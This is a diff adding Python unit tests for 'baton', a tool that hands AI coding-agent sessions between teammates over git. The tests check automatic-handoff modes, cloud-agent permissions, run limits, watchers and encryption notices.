+        for n, mode, sent, kept in ((1, "push", True, True), (2, "snapshot", False, True), (3, "off", False, False)):
+            with self.subTest(mode=mode):
+                # a session of their own: a shared one is held back as soon as the first person has sent it
+                who, sid = "cory-" + mode, "44444444-0000-0000-0000-00000000040%d" % n
+                app = self.clone(who)
+                self.baton(app, "setup", "--name", who, "--partner", "dana", "--continue", "off")
+                self.baton(app, "init", "--auto", mode)
+                self.work(app, sid)
+                started = self.run_automatic(app, sid)
+                refs = self.git(self.d, "--git-dir=" + str(self.remote), "for-each-ref", "--format=%(refname)").split()
+                self.assertEqual([r for r in refs if r in ("refs/baton/%s/session" % who, "refs/heads/baton/" + who)],
+                                 ["refs/baton/%s/session" % who, "refs/heads/baton/" + who] if sent else [])
+                self.assertEqual(bool(list((app.parent / ".baton" / "backups").glob("*/*/meta.json"))), kept)
+                for event in ("PreCompact", "statusline"):
+                    self.assertEqual([a[0] for a in started[event]], [mode] if kept else [], event)
+                self.baton(app, "push", "--session", sid, "--yes")              # handing off yourself always works
+                self.assertIn("meta.json", self.session_files(who))
+
+    def test_setup_doesnt_promise_automatic_handoffs_you_turned_off(self):
+        cory = self.clone("cory")
+        setup = ("setup", "--name", "cory", "--partner", "dana", "--continue", "off")
+        self.assertIn("auto handoff at 95%", self.baton(cory, *setup))
+        for mode, want in (("off", "automatic handoffs are off"), ("snapshot", "local backup only")):
+            self.baton(cory, "init", "--auto", mode)
+            out = self.baton(cory, *setup)
+            self.assertIn(want, out)
+            self.assertNotIn("auto handoff at", out)
+
+    def test_the_guide_doesnt_promise_automatic_handoffs_you_turned_off(self):
+        cory = self.clone("cory")
+        self.baton(cory, "init", "--name", "cory", "--partner", "dana")
+        for mode, promised in (("push", True), ("snapshot", False), ("off", False)):
+            self.baton(cory, "init", "--auto", mode)
+            for page, promise in ((("guide",), "this also happens on its own"), (("guide", "--all"), "hands off on its own")):
+                with self.subTest(mode=mode, page=page):
+                    out = self.baton(cory, *page)
+                    self.assertEqual(promise in out, promised, out)
+                    if page[1:]:
+                        self.assertEqual("asks dana's agent to keep going" in out, promised, out)
+                    self.assertEqual("local backup" in out, mode == "snapshot", out)
+                    self.assertEqual("automatic handoffs are off" in out.lower(), mode == "off", out)
+
+    def test_no_auto_keeps_a_cloud_agent_out_of_automatic_handoffs(self):
+        """It can be reached two ways, a stored token and a label on your handoff PR; --no-auto rules out both."""
+        dana = self.clone("dana")
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        self.baton(dana, "cloud", "announce", "--for", "cory", "--for", "cora")
+        nowhere = {"BATON_ALLOW_ANY_FIRE_URL": "1"}
+        for n, who, no_auto in ((1, "cora", False), (2, "cory", True)):
+            with self.subTest(no_auto=no_auto):
+                sid = "55555555-0000-0000-0000-00000000050%d" % n
+                app = self.clone(who)
+                self.baton(app, "setup", "--name", who, "--partner", "dana", "--continue", "off")
+                if no_auto:
+                    out = self.baton(app, "cloud", "add", "dana", "--url", "http://127.0.0.1:1/fire", "--token-stdin",
+                                     "--no-auto", input="tok\n", **nowhere)
+                    self.assertIn("only when you ask", out)
+                self.work(app, sid)
+                auto = self.baton(app, "push", "--auto", "--reason", "five-hour-96%", "--session", sid, **nowhere)
+                self.assertEqual("dana's cloud agent" in auto, not no_auto, auto)
+                self.assertEqual(self.sent_meta(who)["route"], "local" if no_auto else "cloud")
+                self.baton(app, "push", "--wake", "--session", sid, "--yes", **nowhere)       # asking always works
+                self.assertEqual(self.sent_meta(who)["route"], "cloud")
+
+    def sent_meta(self, who):
+        return json.loads(self.git(self.d, "--git-dir=" + str(self.remote), "cat-file", "blob",
+                                   "refs/baton/%s/session:meta.json" % who))
+
+    def test_an_automatic_handoff_that_isnt_sent_tells_you(self):
+        """Nobody is watching the terminal then, so a refusal has to be a notification."""
+        cory, dana = self.clone("cory"), self.clone("dana")
+        self.baton(cory, "setup", "--name", "cory", "--partner", "dana", "--continue", "off")
+        self.work(cory)
+        seen = ("import sys; sys.path.insert(0, %r); import baton_cli as b; "
+                "b.notify = lambda title, msg: print('NOTIFIED', title, '|', msg); sys.exit(b.main(sys.argv[1:]))"
+                % str(HERE.parent))
+        auto = ("push", "--auto", "--reason", "pre-compact", "--session", self.SID)
+
+        def push(*args, **env):
+            shutil.rmtree(str(cory.parent / ".baton" / "state"), ignore_errors=True)   # not "ran <2 min ago"
+            p = subprocess.run([sys.executable, "-c", seen] + list(args), cwd=str(cory), stdin=subprocess.DEVNULL,
+                               env=dict(baton.try_env(cory.parent), PATH=self.path, **env), capture_output=True,
+                               text=True, encoding="utf-8", timeout=120)
+            told = [line for line in p.stdout.splitlines() if line.startswith("NOTIFIED")]
+            return p.returncode, told, p.stdout + p.stderr
+
+        code, told, out = push(*auto, BATON_ENCRYPT="required")
+        self.assertNotEqual(code, 0, out)
+        self.assertEqual(len(told), 1, out)
+        self.assertIn("dana hasn't published", told[0])
+        self.assertIn("saved locally", told[0])
+        code, told, out = push("push", "--session", self.SID, "--yes", BATON_ENCRYPT="required")
+        self.assertNotEqual(code, 0, out)
+        self.assertEqual(told, [], out)                 # you're there: the error itself says so
+        self.baton(dana, "setup", "--name", "erin", "--partner", "cory", "--continue", "off")
+        code, told, out = push(*auto)                   # a partner name nobody uses, while erin does use baton
+        self.assertNotEqual(code, 0, out)
+        self.assertEqual(len(told), 1, out)
+        self.assertIn("Nobody called dana", told[0])
+        self.assertNotIn("refs/baton/cory/session",
+                         self.git(self.d, "--git-dir=" + str(self.remote), "for-each-ref", "--format=%(refname)"))
+
+    def test_an_automatic_handoff_that_went_unencrypted_says_so_in_the_notification(self):
+        laptop, desk = self.clone("laptop"), self.clone("desk")
+        for app in (laptop, desk):
+            self.baton(app, "setup", "--name", "sam")
+        self.work(laptop)
+        seen = ("import sys; sys.path.insert(0, %r); import baton_cli as b; "
+                "b.notify = lambda title, msg: print('NOTIFIED', title, '|', msg); sys.exit(b.main(sys.argv[1:]))"
+                % str(HERE.parent))
+
+        def told():
+            shutil.rmtree(str(laptop.parent / ".baton" / "state"), ignore_errors=True)     # not "ran <2 min ago"
+            p = subprocess.run([sys.executable, "-c", seen, "push", "--auto", "--reason", "pre-compact", "--session", self.SID],
+                               cwd=str(laptop), stdin=subprocess.DEVNULL, capture_output=True, text=True, encoding="utf-8",
+                               env=dict(baton.try_env(laptop.parent, encrypt=True), PATH=self.path), timeout=120)
+            self.assertEqual(p.returncode, 0, p.stdout + p.stderr)
+            lines = [x for x in p.stdout.splitlines() if x.startswith("NOTIFIED")]
+            self.assertEqual(len(lines), 1, p.stdout)
+            return lines[0]
+        line = told()
+        self.assertIn("NOT encrypted", line)
+        self.assertIn("baton keys trust sam", line)
+        self.assertIn("session.jsonl", self.session_files("sam"))       # it really did go in the open
+        self.approve_machine(laptop, desk)
+        self.assertNotIn("NOT encrypted", told())
+        self.assertNotIn("session.jsonl", self.session_files("sam"))
+
+    def join(self, who, partner=None, home=None):
+        app = self.clone(home or who)
+        self.baton(app, "setup", "--name", who, *(("--partner", partner) if partner else ()))
+        return app
+
+    def cloud_run(self, home):
+        """A fresh cloud container of dana's routine."""
+        app = self.clone(home)
+        self.baton(app, "setup", "--cloud", "--name", "dana-cloud")
+        return app
+
+    def gate(self, run, **extra):
+        return self.baton(run, "gate", "--owner", "dana", CLAUDE_CODE_REMOTE="true", **extra)
+
+    WAKE = ("push", "--no-session", "--wake", "--yes", "--note", "carry on")
+
+    def test_unannounce_stops_the_cloud_agent_until_announced_again(self):
+        cory, dana, run = self.join("cory", "dana"), self.join("dana", "cory"), self.cloud_run("run")
+        self.baton(dana, "lend", "cory", "--runs-per-day", "50")
+        self.baton(cory, *self.WAKE)
+        self.assertIn("go cory", self.gate(run))        # never announced: a routine started with a token goes on working
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        self.assertIn("go cory", self.gate(run))
+        self.baton(dana, "cloud", "unannounce")
+        self.assertIn("stop: dana", self.gate(run))
+        self.baton(dana, "lend", "cory", "--runs-per-day", "40")        # other rules don't turn it back on
+        self.assertIn("stop: dana", self.gate(run))
+        p = self.policy("dana")
+        self.assertFalse(p["cloud_pr"])
+        self.assertTrue(p["cloud_pr_from"])             # a gate from an older baton stops only at a list without cory
+        self.assertNotIn("cory", p["cloud_pr_from"])
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        self.assertIn("go cory", self.gate(run))
+
+    def test_a_handoff_isnt_sent_to_a_cloud_agent_that_was_unannounced(self):
+        cory, dana = self.join("cory", "dana"), self.join("dana", "cory")
+        self.baton(dana, "cloud", "unannounce")
+        nowhere = {"BATON_ALLOW_ANY_FIRE_URL": "1"}
+        self.baton(cory, "cloud", "add", "dana", "--url", "http://127.0.0.1:1/fire", "--token-stdin", input="tok\n", **nowhere)
+        out = self.baton(cory, *self.WAKE, **nowhere)
+        self.assertIn("cloud agent not used: dana", out)
+        self.assertEqual(self.sent_meta("cory")["route"], "local")      # so a watcher can still take it
+
+    def test_rules_the_cloud_agent_cant_read_stop_it(self):
+        cory, _dana, run = self.join("cory", "dana"), self.join("dana", "cory"), self.cloud_run("run")
+        self.baton(cory, *self.WAKE)
+        bad = self.d / "bad"
+        self.git(self.d, "init", "-q", str(bad))
+        (bad / "policy.json").write_text('{"paused": true, "lend"')
+        self.git(bad, "add", "-A")
+        self.git(bad, "commit", "-qm", "x")
+        self.git(bad, "push", "-qf", str(self.remote), "HEAD:refs/baton/dana/policy")
+        self.assertIn("stop:", self.gate(run))
+
+    def test_the_cloud_agent_takes_only_handoffs_meant_for_its_owner(self):
+        cory, dana, run = self.join("cory", "dana"), self.join("dana", "cory"), self.cloud_run("run")
+        self.join("eve", "cory")
+        self.baton(dana, "lend", "cory", "--runs-per-day", "50")
+        self.baton(cory, *self.WAKE, "--to", "eve")
+        self.assertIn("stop: no 'please continue' handoff", self.gate(run))
+        self.baton(cory, "ask", "dana", "add tests")            # cory's latest handoff is eve's: only the message is dana's
+        out = self.gate(run)
+        self.assertIn("go cory-ask", out)
+        self.assertIn("add tests", out)
+        self.assertIn("add tests", self.baton(run, "pull", "--cloud", "--from", "cory-ask", CLAUDE_CODE_REMOTE="true"))
+        self.baton(cory, *self.WAKE, "--to", "Dana")
+        self.baton(cory, "ask", "eve", "only for eve")          # newer, and not dana's
+        out = self.gate(run)
+        self.assertIn("go cory", out)
+        self.assertNotIn("only for eve", out)
+        self.baton(cory, "ask", "dana", "and docs")
+        out = self.gate(run)
+        self.assertEqual(out.splitlines()[0], "go cory")
+        self.assertIn("and docs", out)
+        self.baton(cory, *self.WAKE, "--to", "dana-cloud")
+        self.assertIn("go cory", self.gate(run))
+
+    def test_a_newer_handoff_from_someone_not_allowed_doesnt_block_an_allowed_one(self):
+        cory, dana, run = self.join("cory", "dana"), self.join("dana", "cory"), self.cloud_run("run")
+        eve = self.join("eve", "dana")
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        self.baton(eve, *self.WAKE)
+        self.assertIn("stop: dana hasn't allowed eve", self.gate(run))
+        self.baton(cory, *self.WAKE)
+        self.baton(eve, "ask", "dana", "me first")
+        out = self.gate(run)
+        self.assertIn("go cory", out)
+        self.assertNotIn("me first", out)
+
+    def test_a_handoff_that_names_nobody_still_runs(self):
+        sam, dana, run = self.join("sam"), self.join("dana", "sam"), self.cloud_run("run")
+        self.baton(sam, *self.WAKE)
+        self.assertIsNone(self.sent_meta("sam")["to"])
+        self.assertIn("go sam", self.gate(run))
+        if os.name != "nt":
+            self.assertIn("would start", self.baton(dana, "watch", "--once", "--dry-run", "--repo", str(dana)))
+
+    def test_wake_says_when_your_last_handoff_is_for_someone_else(self):
+        cory = self.join("cory", "dana")
+        self.join("dana", "cory")
+        self.join("eve", "cory")
+        nowhere = {"BATON_ALLOW_ANY_FIRE_URL": "1"}
+        self.baton(cory, *self.WAKE)
+        for who in ("dana", "eve"):
+            self.baton(cory, "cloud", "add", who, "--url", "http://127.0.0.1:1/fire", "--token-stdin", input="tok\n", **nowhere)
+        self.assertIn("--to eve", self.baton(cory, "wake", "eve", **nowhere))
+        self.assertIn("couldn't reach the routine", self.baton(cory, "wake", "dana", ok=False, **nowhere))
+
+    def test_two_cloud_runs_at_once_cant_both_take_the_last_one(self):
+        cory, dana = self.join("cory", "dana"), self.join("dana", "cory")
+        self.baton(dana, "lend", "cory", "--runs-per-day", "1")
+        self.baton(cory, *self.WAKE)
+        first, second = self.cloud_run("run1"), self.cloud_run("run2")
+        same = {"GIT_AUTHOR_DATE": "1700000000 +0000", "GIT_COMMITTER_DATE": "1700000000 +0000"}    # the same second
+        real, other, out = baton.write_bundle_commit, [], io.StringIO()
+
+        def write(*a, **k):
+            if not other:
+                other.append(self.gate(second, **same))
+            return real(*a, **k)
+        env = dict(baton.try_env(first.parent), CLAUDE_CODE_REMOTE="true", PATH=self.path, **same)
+        with mock.patch.dict(os.environ, env, clear=True), mock.patch.object(baton, "BATON_HOME", first.parent / ".baton"), \
+                mock.patch.object(baton, "repo_root", return_value=first), \
+                mock.patch.object(baton, "write_bundle_commit", side_effect=write), mock.patch.object(sys, "stdout", out):
+            baton.cmd_gate(argparse.Namespace(owner="dana"))
+        self.assertIn("go cory", other[0])
+        self.assertNotIn("go cory", out.getvalue())
+        self.assertIn("1 cloud run(s) for today are used", out.getvalue())
+
+    def test_a_cloud_run_that_cant_be_counted_doesnt_start(self):
+        cory, _dana, run = self.join("cory", "dana"), self.join("dana", "cory"), self.cloud_run("run")
+        self.baton(cory, *self.WAKE)
+        hook = self.remote / "hooks" / "update"
+        hook.write_bytes(b'#!/bin/sh\ncase "$1" in *cloud-runs) exit 1;; esac\n')
+        hook.chmod(0o755)
+        out = self.gate(run)
+        self.assertNotIn("go cory", out)
+        self.assertIn("stop: couldn't count this run", out)
+        hook.unlink()
+        self.assertIn("go cory", self.gate(run))
+
+    def test_a_damaged_count_of_todays_runs_stops_the_cloud_agent(self):
+        cory, _dana, run = self.join("cory", "dana"), self.join("dana", "cory"), self.cloud_run("run")
+        self.baton(cory, *self.WAKE)
+        today, w = time.strftime("%Y-%m-%d"), self.d / "count"
+        self.git(self.d, "init", "-q", str(w))
+        for name, text, go in (("runs.json", "{", False), ("runs.json", "[]", False), ("other.json", "{}", False),
+                               ("runs.json", json.dumps({today: 5}), False), ("runs.json", json.dumps({today: {"cory": "x"}}), False),
+                               ("runs.json", json.dumps({"2020-01-01": {"cory": 9}}), True)):
+            with self.subTest(text=text, name=name):
+                for old in w.glob("*.json"):
+                    old.unlink()
+                (w / name).write_text(text)
+                self.git(w, "add", "-A")
+                self.git(w, "commit", "-qm", "x")
+                self.git(w, "push", "-qf", str(self.remote), "HEAD:refs/heads/claude/baton/dana-cloud-runs")
+                self.assertEqual(self.gate(run).startswith("go cory" if go else "stop: can't read"), True)
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_a_watcher_runs_only_handoffs_meant_for_you(self):
+        cory, dana, eve = self.join("cory", "dana"), self.join("dana", "cory"), self.join("eve", "cory")
+
+        def watch(app):
+            return self.baton(app, "watch", "--once", "--dry-run", "--repo", str(app))
+        for send in (("ask", "dana", "continue the parser"), self.WAKE, self.WAKE + ("--relay", "agent:dana:write the tests")):
+            with self.subTest(send=send):
+                self.baton(cory, *send)
+                self.assertIn("would start your Claude", watch(dana))
+                out = watch(eve)
+                self.assertNotIn("would start", out)
+                self.assertIn("is for dana", out)
+        self.baton(cory, "ask", "Eve", "now you")
+        self.assertIn("would start your Claude", watch(eve))
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_a_message_to_you_never_starts_you_on_someone_elses_handoff(self):
+        cory, _dana, eve = self.join("cory", "dana"), self.join("dana", "cory"), self.join("eve", "cory")
+        self.work(cory)
+        self.baton(cory, "push", "--session", self.SID, "--wake", "--yes", BATON_ENCRYPT="off")
+        self.baton(cory, "ask", "eve", "check the docs")
+        said = self.fake_claude()
+        self.assertIn("handed back as eve-night", self.baton(eve, "watch", "--once", "--repo", str(eve)))
+        args = said.read_text(encoding="utf-8")
+        self.assertIn("check the docs", args)
+        self.assertNotIn("--resume", args)
+        self.assertFalse(self.has_session(eve))
+        said.unlink()                                   # a second message, once the first run's worktree is gone
+        shutil.rmtree(str(eve.parent / ".baton" / "worktrees"))
+        self.baton(cory, "ask", "eve", "and the examples")
+        self.assertIn("handed back as eve-night", self.baton(eve, "watch", "--once", "--repo", str(eve)))
+        self.assertIn("and the examples", said.read_text(encoding="utf-8"))
+        self.assertFalse(self.has_session(eve))
+        log = max((eve.parent / ".baton" / "runs").glob("*.log"), key=lambda p: p.stat().st_mtime)
+        self.assertIn("cory-ask", log.read_text(encoding="utf-8"))
+
+    @unittest.skipIf(os.name == "nt" or os.geteuid() == 0, "needs a folder this user can't open")
+    def test_a_message_waits_while_the_last_runs_worktree_cant_be_read(self):
+        cory, eve = self.join("cory", "eve"), self.join("eve", "cory")
+        said = self.fake_claude()
+
+        def watch():
+            return self.baton(eve, "watch", "--once", "--repo", str(eve))
+        self.baton(cory, *self.WAKE)
+        self.assertIn("handed back as eve-night", watch())
+        said.unlink()
+        worktrees = eve.parent / ".baton" / "worktrees"
+        for folder, message in ((worktrees, "and the examples"), (next(worktrees.iterdir()), "and the docs")):
+            with self.subTest(folder=folder.name):
+                self.baton(cory, "ask", "eve", message)
+                folder.chmod(0)
+                try:
+                    out = watch()
+                finally:
+                    folder.chmod(0o700)
+                self.assertIn("cory's handoff is waiting", out)
+                self.assertFalse(said.exists())
+                self.assertIn("handed back as eve-night", watch())          # readable again: it wasn't lost
+                self.assertIn(message, said.read_text(encoding="utf-8"))
+                said.unlink()
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_a_message_that_cant_be_read_waits(self):
+        cory, eve = self.join("cory", "eve"), self.join("eve", "cory")
+        said = self.fake_claude()
+        self.baton(eve, "lend", "cory", "--runs-per-day", "50")
+        self.baton(cory, *self.WAKE)
+        self.assertIn("handed back as eve-night", self.baton(eve, "watch", "--once", "--repo", str(eve)))
+        said.unlink()
+        ref, w = "refs/baton/cory-ask/session", self.d / "damage"
+        self.git(self.d, "clone", "-q", str(self.remote), str(w))
+        for text in (None, "", " \n\n"):                # the file is gone, empty, or blank
+            with self.subTest(text=text):
+                self.baton(cory, "ask", "eve", "and the examples")
+                self.git(w, "fetch", "-q", "origin", ref)
+                self.git(w, "checkout", "-q", "FETCH_HEAD")
+                whole = self.git(w, "rev-parse", "HEAD").strip()
+                if text is None:
+                    self.git(w, "rm", "-q", "HANDOFF.md")
+                else:
+                    (w / "HANDOFF.md").write_text(text, encoding="utf-8")
+                self.git(w, "commit", "-qam", "x")
+                self.git(w, "push", "-qf", "origin", "HEAD:" + ref)
+                out = self.baton(eve, "watch", "--once", "--repo", str(eve))
+                self.assertIn("cory's handoff is waiting: can't read their message", out)
+                self.assertFalse(said.exists())
+                self.git(w, "push", "-qf", "origin", whole + ":" + ref)
+                self.assertIn("handed back as eve-night", self.baton(eve, "watch", "--once", "--repo", str(eve)))
+                self.assertIn("and the examples", said.read_text(encoding="utf-8"))
+                said.unlink()
+
+    def fake_claude(self):
+        said, exe = self.d / "claude.args", self.bin / "claude"
+        exe.write_text("#!%s\nimport sys\nopen(%r, 'a').write('\\n'.join(sys.argv[1:]))\n" % (sys.executable, str(said)))
+        exe.chmod(0o755)
+        return said
+
+    def service(self, app):
+        return app.parent / ("Library/LaunchAgents/dev.baton.watch.plist" if sys.platform == "darwin" else
+                             ".config/systemd/user/baton-watch.service")
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_answering_not_now_stops_what_an_earlier_yes_started(self):
+        dana, dry = self.join("dana", "cory"), {"BATON_DRY_SERVICE": "1"}
+        self.fake_claude()
+        self.baton(dana, "setup", "--continue", "local", **dry)
+        self.assertTrue(self.service(dana).exists())
+        self.baton(dana, "setup", **dry)                                # nobody there to answer: left as it is
+        self.assertTrue(self.service(dana).exists())
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        self.assertIn("stopped the background watcher", self.baton(dana, "setup", "--continue", "off", **dry))
+        self.assertFalse(self.service(dana).exists())
+        self.assertFalse(self.policy("dana")["cloud_pr"])
+        self.assertNotIn("stopped", self.baton(dana, "setup", "--continue", "off", **dry))
+        self.assertIn("work won't continue", self.baton(dana, "setup", **dry))
+        self.baton(dana, "setup", "--continue", "local", **dry)
+        out = self.baton(dana, "setup", **dry)
+        self.assertNotIn("won't continue", out)
+        self.assertIn("stays on", out)
+        self.assertIn("stays on", self.answer(dana, ""))                # Enter keeps what's on
+        self.assertTrue(self.service(dana).exists())
+        self.answer(dana, "3")
+        self.assertFalse(self.service(dana).exists())
+
+    def answer(self, app, reply):
+        """setup's question, answered at a terminal. Returns everything it said."""
+        said = []
+        env = dict(baton.try_env(app.parent), PATH=self.path, BATON_DRY_SERVICE="1")
+        with mock.patch.dict(os.environ, env, clear=True), mock.patch.object(baton.os, "getcwd", return_value=str(app)), \
+                mock.patch.object(baton, "tty", return_value=True), mock.patch.object(baton, "HOME", app.parent), \
+                mock.patch.object(baton, "BATON_HOME", app.parent / ".baton"), \
+                mock.patch.object(baton, "say", side_effect=lambda m="", err=False: said.append(m)), \
+                mock.patch("builtins.input", side_effect=lambda q: said.append(q) or reply):
+            baton.setup_continuation(baton.load_config(), argparse.Namespace(continue_=None))
+        return "\n".join(said)
+
+    def test_enter_keeps_an_announced_cloud_agent_and_off_stops_one_announced_for_nobody_in_particular(self):
+        dana = self.join("dana")                        # no partner
+        self.baton(dana, "cloud", "announce")
+        self.baton(dana, "init", "--partner", "cory")
+        self.assertIn("Enter", self.answer(dana, ""))
+        self.assertEqual(self.policy("dana")["cloud_pr_from"], [])
+        self.assertIn("stays on", self.baton(dana, "setup"))
+        self.baton(dana, "setup", "--continue", "off")
+        self.assertEqual(self.policy("dana")["cloud_pr_from"], [baton.NOBODY])
+
+    def test_off_leaves_an_announcement_from_another_machine_alone(self):
+        dana, desk = self.join("dana", "cory"), self.join("dana", "cory", home="dana-desk")
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        self.baton(desk, "setup", "--continue", "off")
+        self.assertEqual(self.policy("dana")["cloud_pr_from"], ["cory"])
+
+    def test_a_machine_that_never_announced_says_another_ones_cloud_agent_is_still_on(self):
+        dana, desk = self.join("dana", "cory"), self.join("dana", "cory", home="dana-desk")
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        before = self.policy("dana")["cloud_pr_from"]
+        for say_no in (lambda: self.baton(desk, "setup"),       # nobody there to answer; not fetched since the announcement
+                       lambda: self.baton(desk, "setup", "--continue", "off"), lambda: self.baton(desk, "setup"),
+                       lambda: self.answer(desk, "3")):
+            out = say_no()
+            self.assertNotIn("won't continue", out)
+            self.assertIn("your cloud agent still takes teammates' handoffs on %s" % self.remote, out)
+            self.assertIn("baton cloud unannounce", out)
+            self.assertEqual(self.policy("dana")["cloud_pr_from"], before)
+        self.assertNotIn("won't continue", self.answer(desk, ""))
+        self.assertEqual(self.policy("dana")["cloud_pr_from"], before)
+        self.baton(dana, "cloud", "unannounce")                 # off on the other machine: off here too
+        out = self.baton(desk, "setup")
+        self.assertIn("won't continue", out)
+        self.assertNotIn("still takes", out)
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        self.baton(desk, "cloud", "unannounce")                 # what the message says to run works from here
+        self.assertFalse(self.policy("dana")["cloud_pr"])
+        self.assertIn("won't continue", self.baton(desk, "setup"))
+
+    def test_enter_never_undoes_an_announcement_from_another_machine(self):
+        dana, desk = self.join("dana", "cory"), self.join("dana", "cory", home="dana-desk")
+        self.baton(dana, "cloud", "unannounce")
+        self.baton(desk, "cloud", "announce", "--for", "cory")
+        before = self.policy("dana")
+        self.assertIn("Enter: leave it as it is", self.answer(dana, ""))
+        self.assertEqual(self.policy("dana"), before)
+        self.answer(dana, "3")                          # a typed 3 does turn it off
+        self.assertFalse(self.policy("dana")["cloud_pr"])
+
+    def test_a_cloud_agent_whose_unannounce_didnt_get_through_still_counts_as_on(self):
+        dana = self.join("dana", "cory")
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        hook = self.remote / "hooks" / "update"
+        for off in (lambda: self.answer(dana, "3"), lambda: self.baton(dana, "setup", "--continue", "off")):
+            hook.write_bytes(b'#!/bin/sh\ncase "$1" in */policy) exit 1;; esac\n')
+            hook.chmod(0o755)
+            self.baton(dana, "cloud", "unannounce", ok=False)
+            hook.unlink()
+            out = self.baton(dana, "setup")
+            self.assertIn("your cloud agent", out)
+            self.assertIn("stays on", out)
+            self.assertNotIn("won't continue", out)
+            self.assertTrue(self.policy("dana")["cloud_pr"])
+            off()
+            self.assertFalse(self.policy("dana")["cloud_pr"])
+            self.assertIn("won't continue", self.baton(dana, "setup"))
+            self.baton(dana, "cloud", "announce", "--for", "cory")
+
+    def test_the_setup_command_turns_it_off_on_every_3(self):
+        text = (HERE.parent / "commands" / "setup.md").read_text(encoding="utf-8")
+        self.assertRegex(text, r"- 3: run `baton setup --continue off`")
+
+    def test_unannounce_says_which_repos_it_didnt_reach(self):
+        dana = self.join("dana", "cory")
+        self.git(self.d, "clone", "-q", "--bare", str(self.remote), str(self.d / "site.git"))
+        site = dana.parent / "site"
+        self.git(self.d, "clone", "-q", "-b", "main", str(self.d / "site.git"), str(site))
+        for repo in (dana, site):
+            self.baton(repo, "cloud", "announce", "--for", "cory", home=dana.parent)
+        hook = self.remote / "hooks" / "update"
+        hook.write_bytes(b'#!/bin/sh\ncase "$1" in */policy) exit 1;; esac\n')
+        hook.chmod(0o755)
+        out = self.baton(dana, "cloud", "unannounce", ok=False)
+        self.assertNotIn("no longer takes", out)
+        self.assertIn("can still take them on app", out)
+        self.assertTrue(self.policy("dana")["cloud_pr"])
+        hook.unlink()
+        out = self.baton(dana, "cloud", "unannounce")
+        self.assertIn("no longer takes teammates' handoffs on app", out)
+        self.assertIn("site.git", out)                  # announced from here too, and not covered
+        out = self.baton(site, "cloud", "unannounce", home=dana.parent)
+        self.assertIn("no longer takes teammates' handoffs on site", out)
+        self.assertNotIn("app.git", out)
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_not_now_tells_you_about_a_watcher_you_started_yourself(self):
+        dana = self.join("dana", "cory")
+        lock = dana.parent / ".baton" / "locks" / "watcher.lock"
+        lock.parent.mkdir(parents=True, exist_ok=True)
+        lock.write_text(str(os.getpid()))
+        self.assertIn("still running", self.baton(dana, "setup", "--continue", "off"))
+        out = self.answer(dana, "")
+        self.assertIn("Ctrl-C", out)                    # setup can't stop that one, and says so
+        self.assertIn("stays on", out)
+
+    def test_unannounce_outside_the_repo_says_it_wasnt_shared(self):
+        dana = self.join("dana", "cory")
+        self.baton(dana, "cloud", "announce", "--for", "cory")
+        self.assertIn("NOT shared", self.baton(dana.parent, "cloud", "unannounce", home=dana.parent, ok=False))
+        self.assertTrue(self.policy("dana")["cloud_pr"])
+        self.baton(dana, "setup", "--continue", "off")          # saying no again, inside the repo, shares it
+        self.assertEqual((self.policy("dana")["cloud_pr"], self.policy("dana")["cloud_pr_from"]), (False, [baton.NOBODY]))
+
+    def test_a_typo_at_the_question_is_asked_again(self):
+        for answers, on, stops in ((["x", "yes", "2"], "", 0), (["33", "3"], "", 1), (["q", ""], "", 0),
+                                   (["q", ""], "the background watcher", 0)):
+            with self.subTest(answers=answers, on=on), mock.patch.object(baton, "tty", return_value=True), \
+                    mock.patch.object(baton, "continuing_here", return_value=on), \
+                    mock.patch.object(baton, "say"), mock.patch.object(baton, "find_git_root", return_value=None), \
+                    mock.patch.object(baton, "stop_continuing") as stop, \
+                    mock.patch("builtins.input", side_effect=answers) as asked:
+                baton.setup_continuation({"partner": "dana"}, argparse.Namespace(continue_=None))
+                self.assertEqual((asked.call_count, stop.call_count), (len(answers), stops))
+
+    def everyone_sees(self):
+        """All that repo access alone can read: every commit message and file of every handoff on the remote."""
+        p = subprocess.run(["git", "--git-dir=" + str(self.remote), "log", "--all", "-p", "--text", "--format=%B"],
+                           check=True, capture_output=True)
+        return p.stdout.decode("utf-8", "replace")      # encrypted files are in there too, and aren't text
+
+    def sent(self, who, name="meta.json"):
+        text = self.git(self.d, "--git-dir=" + str(self.remote), "cat-file", "blob", "refs/baton/%s/session:%s" % (who, name))
+        return json.loads(text) if name.endswith(".json") else text
+
+    def test_an_encrypted_handoff_keeps_its_title_and_last_prompt_to_the_recipient(self):
+        cory, dana = self.join("cory", "dana"), self.join("dana", "cory")
+        self.work(cory)
+        f = next((cory.parent / ".claude" / "projects").glob("*/%s.jsonl" % self.SID))
+        with open(str(f), "a", encoding="utf-8") as s:
+            s.write(json.dumps({"type": "ai-title", "sessionId": self.SID, "aiTitle": "Buying Initech"}) + "\n")
+            s.write(json.dumps({"type": "last-prompt", "sessionId": self.SID, "lastPrompt": "keep Initech quiet"}) + "\n")
+        out = self.baton(cory, "push", "--session", self.SID, "--note", "first one", "--yes")
+        self.assertIn('"Buying Initech"', out)          # your own receipt still names it
+        self.assertNotIn("Initech", self.everyone_sees())
+        self.assertEqual(self.sent("cory")["session"]["id"], self.SID)
+        self.assertIn('"Buying Initech"', self.baton(dana, "pull", "--from", "cory"))
+
+    def codex_work(self, app, *said):
+        f = app.parent / ".codex" / "sessions" / "2026" / "01" / "01" / ("rollout-2026-01-01T00-00-00-%s.jsonl" % self.SID)
+        f.parent.mkdir(parents=True, exist_ok=True)
+        turns = [{"role": "assistant" if i % 2 else "user", "text": t, "tools": [], "ts": None} for i, t in enumerate(said)]
+        f.write_text(baton.codex_session_text(turns, self.SID, str(app)), encoding="utf-8")
+
+    def test_an_automatic_brief_doesnt_copy_an_encrypted_conversation(self):
